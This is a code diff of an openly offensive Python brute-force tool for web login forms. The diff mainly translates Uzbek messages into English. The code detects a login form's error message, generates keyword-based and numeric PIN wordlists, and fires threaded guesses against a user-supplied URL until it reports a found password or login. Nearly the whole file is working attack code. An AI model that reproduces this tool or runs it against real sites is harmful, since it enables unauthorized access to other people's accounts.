@@ -81,7 +81,6 @@ def _interleave(s, n):
     return results
 
 def generate_digits(length, start=0):
-    """Digit password generator"""
     total = 10 ** length
     return [str(i).zfill(length) for i in range(start, total)]
 
@@ -104,7 +103,7 @@ def detect_fail_text(url, data_sample):
         pass
     return None
 
-# ─── MODE 1: PASSWORD ONLY (WORDLIST) ────────────────────────────────────────
+# ─── MODE 1: PASSWORD ONLY ────────────────────────────────────────────────────
 def mode_password_wordlist():
     print("\n" + "=" * 50)
     print("  MODE: Password Only (Wordlist)")
@@ -114,139 +113,136 @@ def mode_password_wordlist():
     if not url.startswith("http"):
         url = "http://" + url
 
-    field = input("[?] Password field nomi (default: password): ").strip() or "password"
-
-    print("[?] Keywords (vergul bilan):")
+    field = input("[?] Password field name (default: password): ").strip() or "password"
+    print("[?] Keywords (comma separated):")
     raw = input(">>> ").strip()
     keywords = [k.strip() for k in raw.split(',') if k.strip()]
 
     if len(keywords) < 1:
-        print("[-] Kamida 1 ta keyword kerak.")
+        print("[-] At least 1 keyword required.")
         return
 
-    print("\n[*] Xato matni aniqlanmoqda...")
+    print("\n[*] Detecting error message...")
     candidates = detect_fail_text(url, {field: 'PASSWORD'})
     fail_text = select_fail_text(candidates)
 
-    print("\n[*] Wordlist yaratilmoqda...")
+    print("\n[*] Generating wordlist...")
     wordlist = generate_wordlist(keywords)
-    print(f"[+] {len(wordlist)} ta variant")
+    print(f"[+] {len(wordlist)} variants")
 
     crack_single_field(url, field, wordlist, fail_text)
 
-# ─── MODE 2: FIXED USERNAME + PASSWORD (WORDLIST) ─────────────────────────────
+# ─── MODE 2: FIXED USERNAME + PASSWORD ────────────────────────────────────────
 def mode_fixed_username():
     print("\n" + "=" * 50)
-    print("  MODE: Fixed Username + Password (Wordlist)")
+    print("  MODE: Fixed Username + Password")
     print("=" * 50)
 
     url = input("\n[?] URL: ").strip()
     if not url.startswith("http"):
         url = "http://" + url
 
-    username_field = input("[?] Username field nomi (default: username): ").strip() or "username"
-    password_field = input("[?] Password field nomi (default: password): ").strip() or "password"
-
+    username_field = input("[?] Username field name (default: username): ").strip() or "username"
+    password_field = input("[?] Password field name (default: password): ").strip() or "password"
     fixed_username = input("[?] Username: ").strip()
 
-    print("[?] Password keywords (vergul bilan):")
+    print("[?] Password keywords (comma separated):")
     raw = input(">>> ").strip()
     keywords = [k.strip() for k in raw.split(',') if k.strip()]
 
     if not keywords:
-        print("[-] Kamida 1 ta keyword kerak.")
+        print("[-] At least 1 keyword required.")
         return
 
-    print("\n[*] Xato matni aniqlanmoqda...")
+    print("\n[*] Detecting error message...")
     candidates = detect_fail_text(url, {username_field: fixed_username, password_field: 'PASSWORD'})
     fail_text = select_fail_text(candidates)
 
-    print("\n[*] Wordlist yaratilmoqda...")
+    print("\n[*] Generating wordlist...")
     passwords = generate_wordlist(keywords)
-    print(f"[+] {len(passwords)} ta variant")
+    print(f"[+] {len(passwords)} variants")
 
     crack_fixed_username(url, username_field, password_field, fixed_username, passwords, fail_text)
 
-# ─── MODE 3: USERNAME + PASSWORD (BOTH WORDLIST) ──────────────────────────────
+# ─── MODE 3: USERNAME + PASSWORD ──────────────────────────────────────────────
 def mode_both_wordlist():
     print("\n" + "=" * 50)
-    print("  MODE: Username + Password (Both Wordlist)")
+    print("  MODE: Username + Password (Full Bruteforce)")
     print("=" * 50)
 
     url = input("\n[?] URL: ").strip()
     if not url.startswith("http"):
         url = "http://" + url
 
-    username_field = input("[?] Username field nomi (default: username): ").strip() or "username"
-    password_field = input("[?] Password field nomi (default: password): ").strip() or "password"
+    username_field = input("[?] Username field name (default: username): ").strip() or "username"
+    password_field = input("[?] Password field name (default: password): ").strip() or "password"
 
-    print("[?] Username keywords (vergul bilan):")
+    print("[?] Username keywords (comma separated):")
     raw_u = input(">>> ").strip()
     keywords_u = [k.strip() for k in raw_u.split(',') if k.strip()]
 
-    print("[?] Password keywords (vergul bilan):")
+    print("[?] Password keywords (comma separated):")
     raw_p = input(">>> ").strip()
     keywords_p = [k.strip() for k in raw_p.split(',') if k.strip()]
 
     if not keywords_u or not keywords_p:
-        print("[-] Har ikkalasi uchun kamida 1 ta keyword kerak.")
+        print("[-] At least 1 keyword required for both.")
         return
 
-    print("\n[*] Xato matni aniqlanmoqda...")
+    print("\n[*] Detecting error message...")
     candidates = detect_fail_text(url, {username_field: 'admin', password_field: 'PASSWORD'})
     fail_text = select_fail_text(candidates)
 
-    print("\n[*] Username wordlist yaratilmoqda...")
+    print("\n[*] Generating username wordlist...")
     usernames = generate_wordlist(keywords_u)
-    print(f"[+] {len(usernames)} ta username")
+    print(f"[+] {len(usernames)} usernames")
 
-    print("[*] Password wordlist yaratilmoqda...")
+    print("[*] Generating password wordlist...")
     passwords = generate_wordlist(keywords_p)
-    print(f"[+] {len(passwords)} ta password")
+    print(f"[+] {len(passwords)} passwords")
 
     crack_both(url, username_field, password_field, usernames, passwords, fail_text)
 
 # ─── MODE 4: DIGIT PASSWORD ───────────────────────────────────────────────────
 def mode_digit_password():
     print("\n" + "=" * 50)
-    print("  MODE: Digit Password")
+    print("  MODE: Digit Password (PIN Crack)")
     print("=" * 50)
 
     url = input("\n[?] URL: ").strip()
     if not url.startswith("http"):
         url = "http://" + url
 
-    field = input("[?] Password field nomi (default: password): ").strip() or "password"
-
-    digits = input("[?] Necha xonali? (masalan 4, 5, 6): ").strip()
+    field = input("[?] Password field name (default: password): ").strip() or "password"
+    digits = input("[?] How many digits? (e.g. 4, 5, 6): ").strip()
     digits = int(digits) if digits.isdigit() and 1 <= int(digits) <= 10 else 4
 
     total = 10 ** digits
-    start = input(f"[?] Qaysi raqamdan boshlash? (default 0, max {total-1}): ").strip()
+    start = input(f"[?] Start from? (default 0, max {total-1}): ").strip()
     start = int(start) if start.isdigit() else 0
 
-    print("\n[*] Xato matni aniqlanmoqda...")
+    print("\n[*] Detecting error message...")
     candidates = detect_fail_text(url, {field: 'PASSWORD'})
     fail_text = select_fail_text(candidates)
 
-    print(f"\n[*] {'0'*digits} dan {'9'*digits} gacha yaratilmoqda...")
+    print(f"\n[*] Generating from {'0'*digits} to {'9'*digits}...")
     wordlist = generate_digits(digits, start)
-    print(f"[+] {len(wordlist)} ta variant")
+    print(f"[+] {len(wordlist)} variants")
 
     crack_single_field(url, field, wordlist, fail_text)
 
-# ─── HELPER: SELECT FAIL TEXT ─────────────────────────────────────────────────
+# ─── HELPER ───────────────────────────────────────────────────────────────────
 def select_fail_text(candidates):
     if not candidates:
-        return input("[?] Xato matnini qo'lda kiriting: ").strip()
+        return input("[?] Enter error text manually: ").strip()
     elif len(candidates) == 1:
-        print(f"[+] Xato matni topildi: '{candidates[0]}'")
+        print(f"[+] Error text detected: '{candidates[0]}'")
         return candidates[0]
     else:
-        print("[?] Bir nechta variant topildi:")
+        print("[?] Multiple candidates found:")
         for i, c in enumerate(candidates, 1):
             print(f"    {i}. {c}")
-        choice = input(">>> Raqam: ").strip()
+        choice = input(">>> Select number: ").strip()
         return candidates[int(choice) - 1] if choice.isdigit() and 1 <= int(choice) <= len(candidates) else candidates[0]
 
 # ─── CRACK: SINGLE FIELD ──────────────────────────────────────────────────────
@@ -259,7 +255,7 @@ def crack_single_field(url, field, wordlist, fail_text):
     session = requests.Session()
     start = time.time()
 
-    print(f"\n[*] Cracking boshlandi (20 thread). Jami: {total} ta\n")
+    print(f"\n[*] Cracking started (20 threads). Total: {total}\n")
 
     def try_pwd(pwd):
         if stop.is_set():
@@ -281,14 +277,14 @@ def crack_single_field(url, field, wordlist, fail_text):
             if result:
                 stop.set()
                 elapsed = time.time() - start
-                print(f"\n\n[+] PASSWORD TOPILDI: {result}")
-                print(f"[+] Vaqt: {elapsed:.2f}s")
+                print(f"\n\n[+] PASSWORD FOUND: {result}")
+                print(f"[+] Time: {elapsed:.2f}s")
                 found[0] = result
                 break
 
     if not found[0]:
         elapsed = time.time() - start
-        print(f"\n\n[-] Topilmadi. ({elapsed:.2f}s)")
+        print(f"\n\n[-] Not found. ({elapsed:.2f}s)")
     return found[0]
 
 # ─── CRACK: FIXED USERNAME ────────────────────────────────────────────────────
@@ -301,7 +297,7 @@ def crack_fixed_username(url, username_field, password_field, username, password
     session = requests.Session()
     start = time.time()
 
-    print(f"\n[*] Cracking boshlandi (20 thread).")
+    print(f"\n[*] Cracking started (20 threads).")
     print(f"[*] Username: {username} | Passwords: {total}\n")
 
     def try_pwd(pwd):
@@ -324,19 +320,19 @@ def crack_fixed_username(url, username_field, password_field, username, password
             if result:
                 stop.set()
                 elapsed = time.time() - start
-                print(f"\n\n[+] PASSWORD TOPILDI!")
+                print(f"\n\n[+] PASSWORD FOUND!")
                 print(f"[+] Username: {username}")
                 print(f"[+] Password: {result}")
-                print(f"[+] Vaqt: {elapsed:.2f}s")
+                print(f"[+] Time: {elapsed:.2f}s")
                 found[0] = result
                 break
 
     if not found[0]:
         elapsed = time.time() - start
-        print(f"\n\n[-] Topilmadi. ({elapsed:.2f}s)")
+        print(f"\n\n[-] Not found. ({elapsed:.2f}s)")
     return found[0]
 
-# ─── CRACK: BOTH USERNAME + PASSWORD ──────────────────────────────────────────
+# ─── CRACK: BOTH ──────────────────────────────────────────────────────────────
 def crack_both(url, username_field, password_field, usernames, passwords, fail_text):
     escaped = html_escape(fail_text)
     total = len(usernames) * len(passwords)
@@ -346,7 +342,7 @@ def crack_both(url, username_field, password_field, usernames, passwords, fail_t
     session = requests.Session()
     start = time.time()
 
-    print(f"\n[*] Cracking boshlandi (20 thread).")
+    print(f"\n[*] Cracking started (20 threads).")
     print(f"[*] Usernames: {len(usernames)} | Passwords: {len(passwords)} | Total: {total}\n")
 
     def try_login(username, password):
@@ -371,16 +367,16 @@ def crack_both(url, username_field, password_field, usernames, passwords, fail_t
             if result:
                 stop.set()
                 elapsed = time.time() - start
-                print(f"\n\n[+] LOGIN TOPILDI!")
+                print(f"\n\n[+] LOGIN FOUND!")
                 print(f"[+] Username: {result[0]}")
                 print(f"[+] Password: {result[1]}")
-                print(f"[+] Vaqt: {elapsed:.2f}s")
+                print(f"[+] Time: {elapsed:.2f}s")
                 found[0] = result
                 break
 
     if not found[0]:
         elapsed = time.time() - start
-        print(f"\n\n[-] Topilmadi. ({elapsed:.2f}s)")
+        print(f"\n\n[-] Not found. ({elapsed:.2f}s)")
     return found[0]
 
 def print_banner():
@@ -394,10 +390,9 @@ def print_banner():
     """ + f"    v{VERSION} | Author: LeGee | github.com/legee007\n"
     print(banner)
 
-# ─── MAIN MENU ────────────────────────────────────────────────────────────────
+# ─── MAIN ─────────────────────────────────────────────────────────────────────
 def main():
     print_banner()
-    print("=" * 55)
     print("=" * 55)
     print("\n[?] Choose Attack Mode:\n")
     print("  [1] Password Only (Wordlist Attack)")
